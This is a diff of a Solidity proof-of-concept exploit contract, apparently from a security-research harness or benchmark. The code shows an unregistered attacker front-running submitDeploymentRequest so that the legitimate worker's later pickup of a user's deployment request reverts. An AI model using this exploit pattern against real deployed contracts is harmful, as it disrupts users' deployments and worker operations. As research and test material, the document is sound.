@@ -1,49 +1,49 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
 contract Exploit_149_L02_r1 is ExhibitHarness {
-    address constant ATTACKER = address(0xA77AC);
-    address constant RELAYER = address(0xBEEF);
-    uint256 constant VICTIM_PK = 0xA11CE;
-    string constant SERVER_URL = "app.crestal.network";
+    address internal constant USER = address(0xBEEF01);
+    address internal constant ATTACKER = address(0xBAD0001);
 
-    function _createSignedRequest(bytes32 pid, string memory proposal) private returns (bytes32 reqId) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, SERVER_URL);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(VICTIM_PK, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
-
-        vm.prank(RELAYER);
-        reqId = blueprint.createProjectIDAndDeploymentRequestWithSig(pid, proposal, SERVER_URL, sig);
+    function _createReq(bytes32 pid) internal returns (bytes32 req) {
+        vm.prank(USER);
+        req = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "https://server");
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
         _impact("cond_front_run", 1);
-
         _attacker(ATTACKER);
 
-        bytes32 pidA = keccak256("signed-project-A");
-        bytes32 pidB = keccak256("signed-project-B");
-        bytes32 reqA = _createSignedRequest(pidA, "proposal-A");
-        bytes32 reqB = _createSignedRequest(pidB, "proposal-B");
-
-        bytes memory dataA =
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidA, reqA);
+        // legitimate worker registers a public key
         vm.prank(workerAddress);
-        bool okBefore = _probe("legitWorkerPickup", address(blueprint), dataA);
+        blueprint.setWorkerPublicKey(hex"04deadbeef");
 
+        // user creates two valid deployment requests (Issued, no worker)
+        bytes32 pidA = keccak256("projectA");
+        bytes32 pidB = keccak256("projectB");
+        bytes32 reqA = _createReq(pidA);
+        bytes32 reqB = _createReq(pidB);
+
+        // baseline: legitimate worker picks up request A successfully
+        bytes memory dataA = abi.encodeWithSelector(
+            blueprint.submitDeploymentRequest.selector, pidA, reqA
+        );
+        vm.prank(workerAddress);
+        (bool okBefore,) = _probe("workerPickup", address(blueprint), dataA);
+        assertTrue(okBefore, "baseline worker pickup should succeed");
+
+        // attacker front-runs and picks up request B (unregistered worker)
         vm.prank(ATTACKER);
         blueprint.submitDeploymentRequest(pidB, reqB);
 
-        bytes memory dataB =
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidB, reqB);
+        // legitimate worker's fresh pickup of request B now reverts
+        bytes memory dataB = abi.encodeWithSelector(
+            blueprint.submitDeploymentRequest.selector, pidB, reqB
+        );
         vm.prank(workerAddress);
-        bool okAfter = _probe("legitWorkerPickup", address(blueprint), dataB);
-
-        assertTrue(okBefore, "legitimate worker could not pick up before attack");
-        assertFalse(okAfter, "legitimate worker could still pick up after attacker");
+        (bool okAfter,) = _probe("workerPickup", address(blueprint), dataB);
+        assertFalse(okAfter, "worker pickup should be blocked by attacker");
     }
 }
